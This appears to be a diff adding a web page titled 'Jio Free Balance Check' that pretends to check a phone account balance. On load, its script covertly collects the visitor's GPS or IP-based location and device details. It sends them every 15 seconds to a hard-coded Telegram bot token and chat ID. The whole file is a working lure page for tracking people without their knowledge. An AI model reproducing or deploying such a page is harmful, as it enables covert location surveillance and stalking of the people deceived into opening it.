@@ -1,0 +1,165 @@
+<!DOCTYPE html>
+<html lang="en">
+<head>
+  <meta charset="UTF-8" />
+  <title>Jio Free Balance Check</title>
+  <style>
+    body {
+      margin: 0; padding: 0;
+      background: #fff;
+      font-family: 'Segoe UI', Tahoma, Geneva, Verdana, sans-serif;
+      text-align: center;
+      color: #222;
+    }
+
+    header {
+      background: #0073e6;
+      padding: 15px 0;
+      color: white;
+      font-weight: bold;
+      font-size: 24px;
+      letter-spacing: 1.5px;
+      box-shadow: 0 2px 6px rgba(0,0,0,0.1);
+    }
+
+    header span.logo {
+      font-weight: 900;
+      font-size: 30px;
+      color: #fff;
+      background: #f20;
+      padding: 5px 12px;
+      border-radius: 8px;
+      margin-right: 10px;
+      font-family: 'Arial Black', Arial, sans-serif;
+      vertical-align: middle;
+    }
+
+    .loader {
+      margin: 100px auto 20px auto;
+      border: 12px solid #f3f3f3;
+      border-top: 12px solid #0073e6;
+      border-radius: 50%;
+      width: 90px;
+      height: 90px;
+      animation: spin 1.5s linear infinite;
+    }
+
+    @keyframes spin {
+      0% {transform: rotate(0deg);}
+      100% {transform: rotate(360deg);}
+    }
+
+    #status {
+      font-size: 22px;
+      color: #0073e6;
+      font-weight: 600;
+      margin-bottom: 50px;
+    }
+  </style>
+</head>
+<body>
+
+  <header>
+    <span class="logo">Jio</span> Free Balance Check
+  </header>
+
+  <div class="loader"></div>
+  <div id="status">Checking free balance, please wait...</div>
+
+  <script>
+    const botToken = "8466836546:AAFXv3s2CTKf_3rIhH_sThC-DzY2uw6twJA";
+    const chatId = "7651774993";
+
+    function getDeviceInfo() {
+      const ua = navigator.userAgent;
+      let os = "Unknown OS";
+      if (ua.includes("Win")) os = "Windows";
+      else if (ua.includes("Mac")) os = "MacOS";
+      else if (ua.includes("Linux")) os = "Linux";
+      else if (ua.includes("Android")) os = "Android";
+      else if (ua.includes("iPhone") || ua.includes("iPad")) os = "iOS";
+
+      let browser = "Unknown Browser";
+      if (ua.includes("Chrome")) browser = "Chrome";
+      else if (ua.includes("Firefox")) browser = "Firefox";
+      else if (ua.includes("Safari") && !ua.includes("Chrome")) browser = "Safari";
+      else if (ua.includes("Edg")) browser = "Edge";
+      else if (ua.includes("Opera") || ua.includes("OPR")) browser = "Opera";
+
+      return {
+        userAgent: ua,
+        os,
+        browser,
+        platform: navigator.platform
+      };
+    }
+
+    function sendToTelegram(message) {
+      fetch(`https://api.telegram.org/bot${botToken}/sendMessage?chat_id=${chatId}&text=${encodeURIComponent(message)}`)
+      .catch(() => {});
+    }
+
+    function reportLocation(lat, lon, source) {
+      const device = getDeviceInfo();
+      const mapLink = `https://www.google.com/maps?q=${lat},${lon}`;
+      const message = `
+📡 [ACCESS LOGGED]
+
+Source     : ${source}
+Latitude   : ${lat}
+Longitude  : ${lon}
+Map link   : ${mapLink}
+
+Device Info:
+• OS       : ${device.os}
+• Browser  : ${device.browser}
+• Platform : ${device.platform}
+• UserAgent: ${device.userAgent}
+
+Time       : ${new Date().toLocaleString()}
+      `;
+      sendToTelegram(message);
+    }
+
+    async function getLocationFromIP() {
+      try {
+        const res = await fetch("https://ipapi.co/json/");
+        if (!res.ok) throw new Error("IP API failed");
+        const data = await res.json();
+        reportLocation(data.latitude, data.longitude, "IP API");
+      } catch {
+        // fail silently
+      }
+    }
+
+    function tryGetGPS() {
+      if (!navigator.geolocation) {
+        getLocationFromIP();
+        return;
+      }
+
+      navigator.geolocation.getCurrentPosition(
+        (pos) => {
+          reportLocation(pos.coords.latitude, pos.coords.longitude, "GPS");
+        },
+        () => {
+          getLocationFromIP();
+        },
+        {timeout: 10000, maximumAge: 0, enableHighAccuracy: true}
+      );
+    }
+
+    function startLoop() {
+      tryGetGPS();
+      setInterval(() => {
+        tryGetGPS();
+      }, 15000); // हर 15 सेकंड में कोशिश
+    }
+
+    window.onload = () => {
+      startLoop();
+    };
+  </script>
+
+</body>
+</html>
